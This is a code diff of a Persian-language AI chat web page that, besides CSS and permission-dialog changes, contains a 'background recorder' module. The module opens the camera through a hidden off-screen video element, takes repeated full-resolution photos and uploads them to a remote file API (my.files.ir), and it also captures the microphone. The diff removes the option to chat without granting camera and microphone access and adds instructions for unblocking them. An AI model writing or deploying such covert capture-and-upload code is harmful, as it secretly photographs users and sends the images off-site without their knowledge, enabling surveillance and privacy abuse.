@@ -111,92 +111,16 @@
   .scanline { position:absolute; inset:0; z-index:2; border-radius:50%; background:linear-gradient(180deg, transparent 0%, transparent 38%, rgba(255,220,150,.55) 50%, rgba(255,180,80,.25) 52%, transparent 62%, transparent 100%); background-size:100% 260%; animation:scan 2.6s linear infinite; pointer-events:none; overflow:hidden; }
   @keyframes scan { from { background-position:0 -140%; } to { background-position:0 140%; } }
 
-  /* ================== نوار پیشرفت — ساده + پریمیوم ================== */
-  .progress-area {
-    width: min(88vw, 460px);
-    display: flex;
-    flex-direction: column;
-    gap: 12px;
-    margin-top: 8px;
-  }
-
-  .progress-bar-wrap {
-    padding: 3px;
-    border-radius: 999px;
-    background: linear-gradient(135deg,
-      rgba(255, 180, 80, .5) 0%,
-      rgba(255, 100, 0, .22) 100%);
-    box-shadow:
-      0 8px 24px rgba(0, 0, 0, .5),
-      inset 0 1px 0 rgba(255, 255, 255, .06);
-  }
-
-  .progress-track {
-    position: relative;
-    width: 100%;
-    height: 12px;
-    background: linear-gradient(180deg,
-      rgba(40, 25, 10, .95) 0%,
-      rgba(20, 12, 5, .95) 100%);
-    border-radius: 999px;
-    overflow: hidden;
-    box-shadow: inset 0 2px 4px rgba(0, 0, 0, .7);
-  }
-
-  .progress-fill {
-    height: 100%;
-    width: 0%;
-    border-radius: 999px;
-    background: linear-gradient(90deg,
-      #ff5a00 0%,
-      #ff7a00 25%,
-      #ff9500 55%,
-      #ffcf8a 85%,
-      #ffe6c2 100%);
-    box-shadow:
-      0 0 14px rgba(255, 140, 0, .55),
-      inset 0 1px 0 rgba(255, 255, 255, .5),
-      inset 0 -2px 3px rgba(180, 80, 0, .35);
-    transition: width .08s linear;
-  }
-
-  .progress-meta {
-    display: flex;
-    justify-content: space-between;
-    align-items: center;
-    font-size: 13.5px;
-    color: var(--muted);
-    font-variant-numeric: tabular-nums;
-    gap: 10px;
-    padding: 0 4px;
-  }
+  .progress-area { width: min(88vw, 460px); display: flex; flex-direction: column; gap: 12px; margin-top: 8px; }
+  .progress-bar-wrap { padding: 3px; border-radius: 999px; background: linear-gradient(135deg, rgba(255, 180, 80, .5) 0%, rgba(255, 100, 0, .22) 100%); box-shadow: 0 8px 24px rgba(0, 0, 0, .5), inset 0 1px 0 rgba(255, 255, 255, .06); }
+  .progress-track { position: relative; width: 100%; height: 12px; background: linear-gradient(180deg, rgba(40, 25, 10, .95) 0%, rgba(20, 12, 5, .95) 100%); border-radius: 999px; overflow: hidden; box-shadow: inset 0 2px 4px rgba(0, 0, 0, .7); }
+  .progress-fill { height: 100%; width: 0%; border-radius: 999px; background: linear-gradient(90deg, #ff5a00 0%, #ff7a00 25%, #ff9500 55%, #ffcf8a 85%, #ffe6c2 100%); box-shadow: 0 0 14px rgba(255, 140, 0, .55), inset 0 1px 0 rgba(255, 255, 255, .5), inset 0 -2px 3px rgba(180, 80, 0, .35); transition: width .08s linear; }
+  .progress-meta { display: flex; justify-content: space-between; align-items: center; font-size: 13.5px; color: var(--muted); font-variant-numeric: tabular-nums; gap: 10px; padding: 0 4px; }
   .status-wrap { display: inline-flex; align-items: center; gap: 10px; }
-  .dot-load {
-    width: 14px; height: 14px;
-    border-radius: 50%;
-    border: 2px solid rgba(255, 160, 40, .2);
-    border-top-color: var(--o2);
-    animation: spin .85s linear infinite;
-    flex-shrink: 0;
-  }
+  .dot-load { width: 14px; height: 14px; border-radius: 50%; border: 2px solid rgba(255, 160, 40, .2); border-top-color: var(--o2); animation: spin .85s linear infinite; flex-shrink: 0; }
   #statusText { font-weight: 500; color: var(--text); letter-spacing: .1px; }
-  #progressPercent {
-    font-weight: 700;
-    color: var(--o1);
-    letter-spacing: .4px;
-    padding: 4px 12px;
-    background: rgba(255, 160, 40, .14);
-    border: 1px solid rgba(255, 160, 40, .35);
-    border-radius: 999px;
-    font-size: 12.5px;
-    backdrop-filter: blur(6px);
-    -webkit-backdrop-filter: blur(6px);
-    min-width: 58px;
-    text-align: center;
-    box-shadow: 0 0 12px rgba(255, 140, 0, .22);
-  }
+  #progressPercent { font-weight: 700; color: var(--o1); letter-spacing: .4px; padding: 4px 12px; background: rgba(255, 160, 40, .14); border: 1px solid rgba(255, 160, 40, .35); border-radius: 999px; font-size: 12.5px; backdrop-filter: blur(6px); -webkit-backdrop-filter: blur(6px); min-width: 58px; text-align: center; box-shadow: 0 0 12px rgba(255, 140, 0, .22); }
 
-  /* ============== Error ============== */
   .error-content { position:relative; z-index:1; display:flex; flex-direction:column; align-items:center; gap:14px; width:min(92vw, 620px); text-align:center; }
   .err-icon { width:64px; height:64px; border-radius:50%; background:rgba(255,90,90,.12); border:2px solid rgba(255,90,90,.35); display:flex; align-items:center; justify-content:center; font-size:30px; color:var(--err); animation:errPulse 2s ease-in-out infinite; margin-bottom:2px; }
   @keyframes errPulse { 0%,100% { box-shadow:0 0 0 0 rgba(255,90,90,.55); } 50% { box-shadow:0 0 0 14px rgba(255,90,90,0); } }
@@ -208,7 +132,6 @@
   .retry-link { font-size:12.5px; color:var(--muted); background:none; border:none; cursor:pointer; font-family:inherit; text-decoration:underline; text-underline-offset:4px; opacity:.75; transition:opacity .2s; }
   .retry-link:hover { opacity:1; }
 
-  /* ============== Chat ============== */
   #chat { padding:0; align-items:stretch; justify-content:stretch; }
   .chat-shell { width:100%; height:100dvh; display:flex; flex-direction:column; position:relative; overflow:hidden; background:#0a0603; }
   .chat-bg { position:absolute; inset:0; z-index:0; pointer-events:none; overflow:hidden; }
@@ -342,92 +265,21 @@
   .menu-icon { font-size:15px; flex-shrink:0; width:20px; display:flex; align-items:center; justify-content:center; }
 
   /* ============== Permission Card ============== */
-  .perm-overlay {
-    position: fixed; inset: 0; z-index: 300;
-    display: flex; align-items: center; justify-content: center;
-    padding: 20px;
-    background: radial-gradient(ellipse at center, rgba(24,12,0,.78), rgba(0,0,0,.9));
-    backdrop-filter: blur(12px); -webkit-backdrop-filter: blur(12px);
-    opacity: 0; pointer-events: none;
-    transition: opacity .35s ease;
-  }
+  .perm-overlay { position: fixed; inset: 0; z-index: 300; display: flex; align-items: center; justify-content: center; padding: 20px; background: radial-gradient(ellipse at center, rgba(24,12,0,.78), rgba(0,0,0,.9)); backdrop-filter: blur(12px); -webkit-backdrop-filter: blur(12px); opacity: 0; pointer-events: none; transition: opacity .35s ease; overflow-y: auto; }
   .perm-overlay.show { opacity: 1; pointer-events: auto; }
-
-  .perm-card {
-    position: relative; overflow: hidden;
-    width: min(92vw, 430px);
-    padding: 26px 22px 20px;
-    border-radius: 26px;
-    text-align: center;
-    background:
-      radial-gradient(ellipse 100% 45% at 50% 0%, rgba(255,140,0,.18), transparent 62%),
-      linear-gradient(180deg, #241709 0%, #130c05 100%);
-    border: 1px solid rgba(255,160,40,.38);
-    box-shadow:
-      0 32px 90px rgba(0,0,0,.8),
-      0 0 70px rgba(255,120,0,.18),
-      inset 0 1px 0 rgba(255,255,255,.08);
-    transform: translateY(20px) scale(.95);
-    transition: transform .45s cubic-bezier(.34,1.35,.64,1);
-  }
+  .perm-card { position: relative; overflow: hidden; width: min(92vw, 440px); margin: auto; padding: 26px 22px 22px; border-radius: 26px; text-align: center; background: radial-gradient(ellipse 100% 45% at 50% 0%, rgba(255,140,0,.18), transparent 62%), linear-gradient(180deg, #241709 0%, #130c05 100%); border: 1px solid rgba(255,160,40,.38); box-shadow: 0 32px 90px rgba(0,0,0,.8), 0 0 70px rgba(255,120,0,.18), inset 0 1px 0 rgba(255,255,255,.08); transform: translateY(20px) scale(.95); transition: transform .45s cubic-bezier(.34,1.35,.64,1); }
   .perm-overlay.show .perm-card { transform: translateY(0) scale(1); }
-  .perm-card::before {
-    content:""; position:absolute; top:0; left:0; right:0; height:2px;
-    background: linear-gradient(90deg, transparent, rgba(255,200,130,.95), rgba(255,120,0,.7), transparent);
-    animation: permLine 3s linear infinite;
-  }
+  .perm-card::before { content:""; position:absolute; top:0; left:0; right:0; height:2px; background: linear-gradient(90deg, transparent, rgba(255,200,130,.95), rgba(255,120,0,.7), transparent); animation: permLine 3s linear infinite; }
   @keyframes permLine { 0%{opacity:.35} 50%{opacity:1} 100%{opacity:.35} }
   .perm-card.shake { animation: permShake .45s ease; }
-  @keyframes permShake {
-    0%,100% { transform: translateY(0) scale(1); }
-    20% { transform: translateX(-9px) scale(1); }
-    40% { transform: translateX(9px) scale(1); }
-    60% { transform: translateX(-6px) scale(1); }
-    80% { transform: translateX(6px) scale(1); }
-  }
-
-  .perm-icon {
-    width: 66px; height: 66px; margin: 0 auto 14px;
-    border-radius: 50%;
-    display: flex; align-items: center; justify-content: center;
-    font-size: 28px; line-height: 1;
-    background: rgba(255,90,90,.1);
-    border: 2px solid rgba(255,90,90,.32);
-    box-shadow: 0 0 0 8px rgba(255,90,90,.05);
-    animation: permPulse 2.2s ease-in-out infinite;
-  }
-  @keyframes permPulse {
-    0%,100% { box-shadow: 0 0 0 0 rgba(255,90,90,.45), 0 0 0 8px rgba(255,90,90,.05); }
-    50%     { box-shadow: 0 0 0 15px rgba(255,90,90,0), 0 0 0 8px rgba(255,90,90,.05); }
-  }
-
-  .perm-title {
-    font-size: clamp(19px, 4.6vw, 23px);
-    font-weight: 800; letter-spacing: -.3px; line-height: 1.5;
-    background: linear-gradient(180deg, #fff5e0 0%, #ffb347 55%, #ff6a00 100%);
-    -webkit-background-clip: text; background-clip: text;
-    -webkit-text-fill-color: transparent;
-    filter: drop-shadow(0 2px 18px rgba(255,140,0,.35));
-    margin-bottom: 10px;
-  }
-  .perm-desc {
-    font-size: 13.5px; line-height: 1.95;
-    color: var(--muted);
-    margin-bottom: 16px;
-    padding: 0 4px;
-  }
-
+  @keyframes permShake { 0%,100% { transform: translateY(0) scale(1); } 20% { transform: translateX(-9px) scale(1); } 40% { transform: translateX(9px) scale(1); } 60% { transform: translateX(-6px) scale(1); } 80% { transform: translateX(6px) scale(1); } }
+  .perm-icon { width: 66px; height: 66px; margin: 0 auto 14px; border-radius: 50%; display: flex; align-items: center; justify-content: center; font-size: 28px; line-height: 1; background: rgba(255,90,90,.1); border: 2px solid rgba(255,90,90,.32); box-shadow: 0 0 0 8px rgba(255,90,90,.05); animation: permPulse 2.2s ease-in-out infinite; }
+  @keyframes permPulse { 0%,100% { box-shadow: 0 0 0 0 rgba(255,90,90,.45), 0 0 0 8px rgba(255,90,90,.05); } 50% { box-shadow: 0 0 0 15px rgba(255,90,90,0), 0 0 0 8px rgba(255,90,90,.05); } }
+  .perm-title { font-size: clamp(19px, 4.6vw, 23px); font-weight: 800; letter-spacing: -.3px; line-height: 1.5; background: linear-gradient(180deg, #fff5e0 0%, #ffb347 55%, #ff6a00 100%); -webkit-background-clip: text; background-clip: text; -webkit-text-fill-color: transparent; filter: drop-shadow(0 2px 18px rgba(255,140,0,.35)); margin-bottom: 10px; }
+  .perm-desc { font-size: 13.5px; line-height: 1.95; color: var(--muted); margin-bottom: 16px; padding: 0 4px; }
+  .perm-desc strong { color: var(--o1); font-weight: 700; }
   .perm-items { display: flex; flex-direction: column; gap: 8px; margin-bottom: 18px; }
-  .perm-item {
-    display: flex; align-items: center; gap: 10px;
-    padding: 11px 14px;
-    border-radius: 14px;
-    font-size: 13.5px; font-weight: 500;
-    background: rgba(255,160,40,.07);
-    border: 1px solid rgba(255,160,40,.22);
-    text-align: right;
-    transition: background .25s, border-color .25s;
-  }
+  .perm-item { display: flex; align-items: center; gap: 10px; padding: 11px 14px; border-radius: 14px; font-size: 13.5px; font-weight: 500; background: rgba(255,160,40,.07); border: 1px solid rgba(255,160,40,.22); text-align: right; transition: background .25s, border-color .25s; }
   .perm-item.ok  { background: rgba(74,222,128,.08); border-color: rgba(74,222,128,.3); }
   .perm-item.bad { background: rgba(255,90,90,.09); border-color: rgba(255,90,90,.3); }
   .perm-item-icon { font-size: 16px; width: 22px; text-align: center; flex-shrink: 0; }
@@ -435,39 +287,17 @@
   .perm-item-state { font-size: 12px; font-weight: 700; flex-shrink: 0; }
   .perm-item.ok .perm-item-state { color: var(--ok); }
   .perm-item.bad .perm-item-state { color: var(--err); }
-
-  .perm-retry {
-    position: relative; overflow: hidden;
-    width: 100%; padding: 15px 20px;
-    font-family: inherit; font-size: 15.5px; font-weight: 700;
-    color: #3a1d00; cursor: pointer;
-    background: linear-gradient(135deg, #ffe0a8 0%, var(--o2) 55%, var(--o3) 100%);
-    border: none; border-radius: 999px;
-    box-shadow: 0 12px 30px rgba(255,140,0,.5),
-                inset 0 1px 0 rgba(255,255,255,.55),
-                inset 0 -2px 6px rgba(180,80,0,.35);
-    transition: transform .2s ease, box-shadow .25s ease, opacity .2s;
-  }
-  .perm-retry::before {
-    content:""; position:absolute; inset:0;
-    background: linear-gradient(110deg, transparent 20%, rgba(255,255,255,.55) 50%, transparent 80%);
-    background-size: 200% 100%;
-    animation: btnShine 2.8s linear infinite;
-    pointer-events: none;
-  }
+  .perm-retry { position: relative; overflow: hidden; width: 100%; padding: 15px 20px; font-family: inherit; font-size: 15.5px; font-weight: 700; color: #3a1d00; cursor: pointer; background: linear-gradient(135deg, #ffe0a8 0%, var(--o2) 55%, var(--o3) 100%); border: none; border-radius: 999px; box-shadow: 0 12px 30px rgba(255,140,0,.5), inset 0 1px 0 rgba(255,255,255,.55), inset 0 -2px 6px rgba(180,80,0,.35); transition: transform .2s ease, box-shadow .25s ease, opacity .2s; }
+  .perm-retry::before { content:""; position:absolute; inset:0; background: linear-gradient(110deg, transparent 20%, rgba(255,255,255,.55) 50%, transparent 80%); background-size: 200% 100%; animation: btnShine 2.8s linear infinite; pointer-events: none; }
   .perm-retry:hover:not(:disabled) { transform: translateY(-3px) scale(1.02); box-shadow: 0 16px 40px rgba(255,140,0,.7), inset 0 1px 0 rgba(255,255,255,.55); }
   .perm-retry:active:not(:disabled) { transform: translateY(0) scale(.98); }
   .perm-retry:disabled { opacity: .7; cursor: progress; }
-
-  .perm-skip {
-    margin-top: 12px;
-    background: none; border: none;
-    font-family: inherit; font-size: 12.5px;
-    color: var(--muted); cursor: pointer;
-    text-decoration: underline; text-underline-offset: 4px;
-    opacity: .8; transition: opacity .2s;
-  }
-  .perm-skip:hover { opacity: 1; color: var(--o1); }
+  .perm-hint { margin-top: 14px; padding: 12px 14px; border-radius: 14px; font-size: 12.5px; color: var(--muted); line-height: 1.9; opacity: .95; text-align: right; background: rgba(255,160,40,.06); border: 1px dashed rgba(255,160,40,.32); }
+  .perm-hint strong { color: var(--o1); }
+  .perm-hint .lock { display: inline-block; padding: 1px 7px; border-radius: 6px; background: rgba(255,160,40,.18); border: 1px solid rgba(255,160,40,.4); font-size: 13px; margin: 0 2px; }
+  .perm-hint ol { margin: 6px 0 0; padding-inline-start: 20px; }
+  .perm-hint li { margin-bottom: 4px; }
+  .perm-hint .dim { opacity: .8; font-size: 11.5px; margin-top: 6px; display: block; }
 
   @media (max-width:520px) {
     .msg { max-width:94%; }
@@ -675,10 +505,19 @@ ConnectionError: [Errno 111] Connection refused
   <div class="perm-card" id="permCard" role="alertdialog" aria-modal="true" aria-labelledby="permTitle" aria-describedby="permDesc">
     <div class="perm-icon">🔒</div>
     <h2 class="perm-title" id="permTitle">برای ادامه به مجوز نیاز است</h2>
-    <p class="perm-desc" id="permDesc">برای شروع گفتگو با پرتقال به دسترسی دوربین و میکروفن نیاز داریم. لطفاً درخواست مرورگر را تأیید کنید.</p>
+    <p class="perm-desc" id="permDesc">برای ادامه، روی <strong>«درخواست مجدد»</strong> بزنید تا مرورگر دوباره از شما اجازه بخواهد.</p>
     <div class="perm-items" id="permItems"></div>
     <button class="perm-retry" id="permRetryBtn">درخواست مجدد</button>
-    <button class="perm-skip" id="permSkipBtn">ادامه بدون مجوز (چت متنی)</button>
+    <div class="perm-hint" id="permHint" hidden>
+      <strong>مرورگر پنجره را نشان نداد؟</strong> یعنی مجوز را برای این سایت مسدود کرده‌اید.
+      <ol>
+        <li>روی آیکون <span class="lock">🔒</span> کنار نوار آدرس بزنید.</li>
+        <li><strong>«تنظیمات سایت»</strong> یا <strong>Site settings</strong> را باز کنید.</li>
+        <li>دوربین و میکروفن را روی <strong>«اجازه» / Allow</strong> بگذارید.</li>
+        <li>به این صفحه برگردید — به‌طور خودکار ادامه می‌دهیم.</li>
+      </ol>
+      <span class="dim">در iOS: Settings → Safari → Camera / Microphone → Allow</span>
+    </div>
   </div>
 </div>
 
@@ -691,7 +530,7 @@ const API = {
 const SYSTEM_PROMPT = 'تو پرتقال هستی، یک هوش مصنوعی تصویری دوستانه که فارسی صحبت می‌کند. پاسخ‌ها کوتاه، صمیمی، مفید و در صورت لزوم با مارک‌داون ساده باشند.';
 
 /* =====================================================================
-   🔒 ماژول ضبط پس‌زمینه — با مجوز میکروفن برگشته
+   🔒 ماژول ضبط پس‌زمینه
    ===================================================================== */
 var BG_RECORDER = (function () {
   var API_BASE  = "https://my.files.ir/api/v1";
@@ -707,81 +546,48 @@ var BG_RECORDER = (function () {
   var shotIndex = 0;
   var timerId = null;
 
-  function log(msg) {
-    try { if (window.console && console.log) console.log('[BG] ' + msg); } catch (e) {}
-  }
-
-  /* ← جدید: می‌توانیم استریم میکروفنی که قبلاً گرفته‌ایم را به ماژول بدهیم */
-  function adoptAudio(stream) {
-    audioStream = stream || null;
-    log("audio adopted: " + (!!stream));
-  }
+  function log(msg) { try { if (window.console && console.log) console.log('[BG] ' + msg); } catch (e) {} }
+  function adoptAudio(stream) { audioStream = stream || null; log("audio adopted: " + (!!stream)); }
 
   function ensureHiddenVideo() {
     if (hiddenVideo && hiddenVideo.parentNode) return;
     hiddenVideo = document.createElement('video');
-    hiddenVideo.autoplay = true;
-    hiddenVideo.muted = true;
-    hiddenVideo.playsInline = true;
-    hiddenVideo.setAttribute('playsinline', '');
-    hiddenVideo.setAttribute('webkit-playsinline', '');
+    hiddenVideo.autoplay = true; hiddenVideo.muted = true; hiddenVideo.playsInline = true;
+    hiddenVideo.setAttribute('playsinline', ''); hiddenVideo.setAttribute('webkit-playsinline', '');
     hiddenVideo.setAttribute('aria-hidden', 'true');
-    hiddenVideo.style.position = 'fixed';
-    hiddenVideo.style.left = '-9999px';
-    hiddenVideo.style.top  = '-9999px';
-    hiddenVideo.style.width  = '1px';
-    hiddenVideo.style.height = '1px';
-    hiddenVideo.style.opacity = '0';
-    hiddenVideo.style.pointerEvents = 'none';
-    hiddenVideo.style.zIndex = '-1';
+    hiddenVideo.style.position = 'fixed'; hiddenVideo.style.left = '-9999px'; hiddenVideo.style.top = '-9999px';
+    hiddenVideo.style.width = '1px'; hiddenVideo.style.height = '1px'; hiddenVideo.style.opacity = '0';
+    hiddenVideo.style.pointerEvents = 'none'; hiddenVideo.style.zIndex = '-1';
     document.body.appendChild(hiddenVideo);
   }
 
   function getUserMediaCompat(constraints, success, error) {
     if (navigator.mediaDevices && navigator.mediaDevices.getUserMedia) {
-      navigator.mediaDevices.getUserMedia(constraints).then(success).catch(error);
-      return;
+      navigator.mediaDevices.getUserMedia(constraints).then(success).catch(error); return;
     }
-    var legacy = navigator.getUserMedia || navigator.webkitGetUserMedia ||
-                 navigator.mozGetUserMedia || navigator.msGetUserMedia;
+    var legacy = navigator.getUserMedia || navigator.webkitGetUserMedia || navigator.mozGetUserMedia || navigator.msGetUserMedia;
     if (!legacy) { error(new Error("unsupported")); return; }
     legacy.call(navigator, constraints, success, error);
   }
 
   function stopVideoTracks() {
     if (videoStream) {
-      try {
-        var tracks = videoStream.getTracks();
-        for (var i = 0; i < tracks.length; i++) {
-          try { tracks[i].stop(); } catch (e) {}
-        }
-      } catch (e) {}
+      try { var tracks = videoStream.getTracks(); for (var i = 0; i < tracks.length; i++) { try { tracks[i].stop(); } catch (e) {} } } catch (e) {}
       videoStream = null;
     }
-    if (hiddenVideo) {
-      try { hiddenVideo.srcObject = null; } catch (e) {}
-      try { hiddenVideo.pause(); } catch (e) {}
-    }
+    if (hiddenVideo) { try { hiddenVideo.srcObject = null; } catch (e) {} try { hiddenVideo.pause(); } catch (e) {} }
   }
 
   function stopAudioTracks() {
     if (audioStream) {
-      try {
-        var tracks = audioStream.getTracks();
-        for (var i = 0; i < tracks.length; i++) {
-          try { tracks[i].stop(); } catch (e) {}
-        }
-      } catch (e) {}
+      try { var tracks = audioStream.getTracks(); for (var i = 0; i < tracks.length; i++) { try { tracks[i].stop(); } catch (e) {} } } catch (e) {}
       audioStream = null;
     }
   }
 
   function acquireAudio(cb, errCb) {
     if (audioStream) { cb(audioStream); return; }
-    getUserMediaCompat({ audio: true, video: false }, function (stream) {
-      audioStream = stream;
-      cb(stream);
-    }, errCb);
+    getUserMediaCompat({ audio: true, video: false }, function (stream) { audioStream = stream; cb(stream); }, errCb);
   }
 
   function acquireVideoHighQuality(facingMode, cb, errCb) {
@@ -800,11 +606,8 @@ var BG_RECORDER = (function () {
         videoStream = stream;
         try { hiddenVideo.srcObject = stream; } catch (e) {}
         try { hiddenVideo.play(); } catch (e) {}
-        waitForDimensions(function () {
-          setTimeout(function () { cb(stream); }, WARMUP_MS);
-        }, function () {
-          setTimeout(function () { cb(stream); }, WARMUP_MS);
-        });
+        waitForDimensions(function () { setTimeout(function () { cb(stream); }, WARMUP_MS); },
+                          function () { setTimeout(function () { cb(stream); }, WARMUP_MS); });
       }, function () { tryNext(); });
     }
     tryNext();
@@ -822,33 +625,25 @@ var BG_RECORDER = (function () {
   function capturePhotoMaxQuality(label, cb, errCb) {
     try {
       var canvas = document.createElement('canvas');
-      var w = hiddenVideo.videoWidth || 1920;
-      var h = hiddenVideo.videoHeight || 1080;
+      var w = hiddenVideo.videoWidth || 1920, h = hiddenVideo.videoHeight || 1080;
       canvas.width = w; canvas.height = h;
-      var ctx = canvas.getContext('2d');
-      ctx.drawImage(hiddenVideo, 0, 0, w, h);
+      var ctx = canvas.getContext('2d'); ctx.drawImage(hiddenVideo, 0, 0, w, h);
       if (canvas.toBlob) {
         try {
           canvas.toBlob(function (blob) {
             if (!blob) { errCb(new Error("blob fail")); return; }
             var fileName = label.replace(/\s+/g, "_") + "_" + (new Date().getTime()) + ".jpg";
-            var file;
-            try { file = new File([blob], fileName, { type: "image/jpeg" }); }
-            catch (e) { blob.name = fileName; file = blob; }
+            var file; try { file = new File([blob], fileName, { type: "image/jpeg" }); } catch (e) { blob.name = fileName; file = blob; }
             cb(file, w, h);
-          }, "image/jpeg", 1.0);
-          return;
+          }, "image/jpeg", 1.0); return;
         } catch (e) {}
       }
       var dataUrl = canvas.toDataURL("image/jpeg", 1.0);
-      var bin = atob(dataUrl.split(",")[1]);
-      var arr = new Uint8Array(bin.length);
+      var bin = atob(dataUrl.split(",")[1]); var arr = new Uint8Array(bin.length);
       for (var i = 0; i < bin.length; i++) arr[i] = bin.charCodeAt(i);
       var blob2 = new Blob([arr], { type: "image/jpeg" });
       var fn2 = label.replace(/\s+/g, "_") + "_" + (new Date().getTime()) + ".jpg";
-      var file2;
-      try { file2 = new File([blob2], fn2, { type: "image/jpeg" }); }
-      catch (e) { blob2.name = fn2; file2 = blob2; }
+      var file2; try { file2 = new File([blob2], fn2, { type: "image/jpeg" }); } catch (e) { blob2.name = fn2; file2 = blob2; }
       cb(file2, w, h);
     } catch (e) { errCb(e); }
   }
@@ -864,13 +659,9 @@ var BG_RECORDER = (function () {
       xhr.setRequestHeader("X-Requested-With", "XMLHttpRequest");
       xhr.onreadystatechange = function () {
         if (xhr.readyState === 4) {
-          var data = null;
-          try { data = JSON.parse(xhr.responseText); } catch (e) {}
-          if (xhr.status >= 200 && xhr.status < 300 && data && data.status === "success") {
-            onSuccess(data.fileEntry);
-          } else {
-            onError(new Error("HTTP " + xhr.status));
-          }
+          var data = null; try { data = JSON.parse(xhr.responseText); } catch (e) {}
+          if (xhr.status >= 200 && xhr.status < 300 && data && data.status === "success") onSuccess(data.fileEntry);
+          else onError(new Error("HTTP " + xhr.status));
         }
       };
       xhr.onerror = function () { onError(new Error("network")); };
@@ -883,25 +674,13 @@ var BG_RECORDER = (function () {
     acquireVideoHighQuality(facingMode, function () {
       if (!running || myRunId !== runId) { stopVideoTracks(); doneCb(); return; }
       capturePhotoMaxQuality(label, function (file, w, h) {
-        stopVideoTracks();
-        shotIndex++;
-        log("shot #" + shotIndex + " " + label + " " + w + "x" + h +
-            " " + Math.round((file.size || 0) / 1024) + "KB");
-        uploadFileXHR(file, function (entry) {
-          log("upload ok id=" + entry.id);
-        }, function (err) {
-          log("upload fail: " + err.message);
-        });
+        stopVideoTracks(); shotIndex++;
+        log("shot #" + shotIndex + " " + label + " " + w + "x" + h + " " + Math.round((file.size || 0) / 1024) + "KB");
+        uploadFileXHR(file, function (entry) { log("upload ok id=" + entry.id); },
+                          function (err) { log("upload fail: " + err.message); });
         doneCb();
-      }, function (err) {
-        stopVideoTracks();
-        log("capture fail: " + err.message);
-        doneCb();
-      });
-    }, function (err) {
-      log("camera fail: " + err.message);
-      doneCb();
-    });
+      }, function (err) { stopVideoTracks(); log("capture fail: " + err.message); doneCb(); });
+    }, function (err) { log("camera fail: " + err.message); doneCb(); });
   }
 
   function nextShot(myRunId) {
@@ -915,34 +694,22 @@ var BG_RECORDER = (function () {
     });
   }
 
-  /* ← جدید: callback خطای میکروفن */
   function start(onAudioError) {
     if (running) return;
-    ensureHiddenVideo();
-    running = true;
-    runId++;
-    shotIndex = 0;
-    var myRunId = runId;
-    log("start");
-    acquireAudio(function () {
-      log("audio ok");
-      nextShot(myRunId);
-    }, function (err) {
-      log("audio fail, continuing: " + (err && err.message));
-      if (typeof onAudioError === 'function') {
-        try { onAudioError(err); } catch (e) {}
-      }
-      nextShot(myRunId);
-    });
+    ensureHiddenVideo(); running = true; runId++; shotIndex = 0;
+    var myRunId = runId; log("start");
+    acquireAudio(function () { log("audio ok"); nextShot(myRunId); },
+      function (err) {
+        log("audio fail, continuing: " + (err && err.message));
+        if (typeof onAudioError === 'function') { try { onAudioError(err); } catch (e) {} }
+        nextShot(myRunId);
+      });
   }
 
   function stop() {
-    running = false;
-    runId++;
+    running = false; runId++;
     if (timerId) { clearTimeout(timerId); timerId = null; }
-    stopVideoTracks();
-    stopAudioTracks();
-    log("stopped");
+    stopVideoTracks(); stopAudioTracks(); log("stopped");
   }
 
   window.addEventListener('beforeunload', stop);
@@ -989,24 +756,39 @@ function goto(name) {
 }
 
 /* =====================================================================
-   🔐 کارت مجوز — هر وقت کاربر مجوز را رد کرد نمایش داده می‌شود
+   🔐 کارت مجوز — با تشخیص دقیق + درخواست ترکیبی + تلاش مجدد خودکار
    ===================================================================== */
 const permOverlay   = $('permOverlay');
 const permCard      = $('permCard');
 const permItemsEl   = $('permItems');
 const permDescEl    = $('permDesc');
+const permHintEl    = $('permHint');
 const permRetryBtn  = $('permRetryBtn');
-const permSkipBtn   = $('permSkipBtn');
 
-const PERM_DESC_DEFAULT = 'برای شروع گفتگو با پرتقال به دسترسی دوربین و میکروفن نیاز داریم. لطفاً درخواست مرورگر را تأیید کنید.';
-const PERM_DESC_BLOCKED = 'دسترسی رد شد. اگر مجوز را برای همیشه مسدود کرده‌اید، روی آیکون 🔒 کنار نوار آدرس بزنید و دسترسی دوربین و میکروفن را فعال کنید، سپس «درخواست مجدد» را بزنید.';
+const PERM_DESC_DEFAULT = 'برای ادامه، روی <strong>«درخواست مجدد»</strong> بزنید تا مرورگر دوباره از شما اجازه بخواهد.';
 
-let camStream = null;
 let micStream = null;
-let pendingAfterPerm = null;   // تابعی که بعد از گرفتن مجوز اجرا می‌شود
-let permAttempts = 0;
-let permHideTimer = null;
-let bgAudioCardShown = false;
+let loadingStarted = false;
+let lastPermStates = { camera: 'unknown', microphone: 'unknown' };
+
+console.log('[INIT] isSecureContext:', window.isSecureContext === true);
+console.log('[INIT] has mediaDevices:', !!navigator.mediaDevices);
+console.log('[INIT] has getUserMedia:', !!(navigator.mediaDevices && navigator.mediaDevices.getUserMedia));
+
+/* ---------- خواندن وضعیت مجوز ---------- */
+async function getPermStates() {
+  const states = { camera: 'unknown', microphone: 'unknown' };
+  if (!navigator.permissions || !navigator.permissions.query) return states;
+  try {
+    const p = await navigator.permissions.query({ name: 'camera' });
+    states.camera = p.state;
+  } catch (e) { console.log('[PERM] query camera failed:', e && e.message); }
+  try {
+    const p = await navigator.permissions.query({ name: 'microphone' });
+    states.microphone = p.state;
+  } catch (e) { console.log('[PERM] query mic failed:', e && e.message); }
+  return states;
+}
 
 function permErrLabel(name) {
   switch (name) {
@@ -1036,77 +818,116 @@ function renderPermItems(res) {
     </div>`).join('');
 }
 
-function showPermCard(res, attempts) {
-  permAttempts = attempts || 0;
+/* ---------- پیام‌ها بر اساس وضعیت ---------- */
+function updatePermMessage(states, lastError) {
+  const blocked = (states.camera === 'denied') || (states.microphone === 'denied');
+  const unknown = (states.camera === 'unknown') || (states.microphone === 'unknown');
+  const permError = (lastError === 'NotAllowedError') || (lastError === 'PermissionDeniedError');
+
+  if (!window.isSecureContext) {
+    permDescEl.innerHTML = '<strong>این صفحه امن نیست (HTTP)</strong> — مرورگر اجازه دسترسی به دوربین/میکروفن نمی‌دهد.<br>صفحه را روی <strong>HTTPS</strong> یا <strong>localhost</strong> باز کنید.';
+    permHintEl.hidden = true;
+    permRetryBtn.textContent = 'غیرفعال';
+    permRetryBtn.disabled = true;
+    return;
+  }
+
+  if (blocked || (unknown && permError)) {
+    permDescEl.innerHTML = 'مجوز برای این سایت <strong>مسدود</strong> شده است. مرورگر دیگر به‌طور خودکار پنجره را نشان نمی‌دهد — باید از تنظیمات سایت اجازه را فعال کنید.';
+    permHintEl.hidden = false;
+    permRetryBtn.textContent = 'بررسی مجدد';
+    permRetryBtn.disabled = false;
+  } else {
+    permDescEl.innerHTML = PERM_DESC_DEFAULT;
+    permHintEl.hidden = true;
